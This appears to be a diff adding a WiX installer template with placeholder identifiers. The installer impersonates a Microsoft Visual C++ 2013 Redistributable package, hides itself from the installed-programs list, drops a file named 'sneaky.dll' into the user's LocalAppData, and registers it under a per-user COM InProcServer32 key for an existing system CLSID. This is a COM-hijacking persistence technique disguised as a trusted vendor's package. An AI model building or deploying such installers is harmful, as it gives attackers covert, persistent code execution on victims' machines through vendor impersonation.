@@ -1,0 +1,25 @@
+<Wix xmlns="http://schemas.microsoft.com/wix/2006/wi">
+    <Product Name="Microsoft Visual C++ 2013 Redistributable (64) - 12.0.41209" Manufacturer="Microsoft Corporation" Id="*" UpgradeCode="AAAAAAAA-BBBB-CCCC-DDDD-EEEEEEEEEEEE" Language="1033" Version="12.0.41209">
+        <Package Manufacturer="Microsoft Corporation" InstallerVersion="400" Compressed="yes" InstallPrivileges="limited" InstallScope="perUser" />
+        <Property Id="ARPSYSTEMCOMPONENT" Value="1"/>
+        <Property Id="ARPNOREPAIR" Value="yes" Secure="yes"/>
+        <Property Id="ARPNOMODIFY" Value="yes" Secure="yes"/>
+        <Media Id="1" Cabinet="CHANGEME_1.cab" EmbedCab="yes" CompressionLevel="high"/>
+        <SetDirectory Id="CHANGEME_2" Value="[%LOCALAPPDATA]\VcRedist"/>
+        <Directory Id="TARGETDIR" Name="SourceDir">
+            <Directory Id="CHANGEME_2"/>
+        </Directory>
+        <DirectoryRef Id="CHANGEME_2">
+            <Component Id="CHANGEME_3" Guid="CHANGEME_4">
+                <File Id="CHANGEME_5" Name="sneaky.dll" Source="sneaky.dll" KeyPath="yes"/>
+                <RegistryKey Root="HKCU" Key="Software\Classes\CLSID\{4590F811-1D3A-11D0-891F-00AA004B2E24}\InProcServer32" ForceCreateOnInstall="yes" ForceDeleteOnUninstall="yes">
+                    <RegistryValue Type="string" Value="[CHANGEME_2]sneaky.dll"/>
+                    <RegistryValue Name="ThreadingModel" Type="string" Value="Both"/>
+                </RegistryKey>
+            </Component>
+        </DirectoryRef>
+        <Feature Id="MainProgram" Title="Microsoft Visual C++ 2013 Redistributable (64) - 12.0.41209" Level="1">
+            <ComponentRef Id="CHANGEME_3"/>
+        </Feature>
+    </Product>
+</Wix>
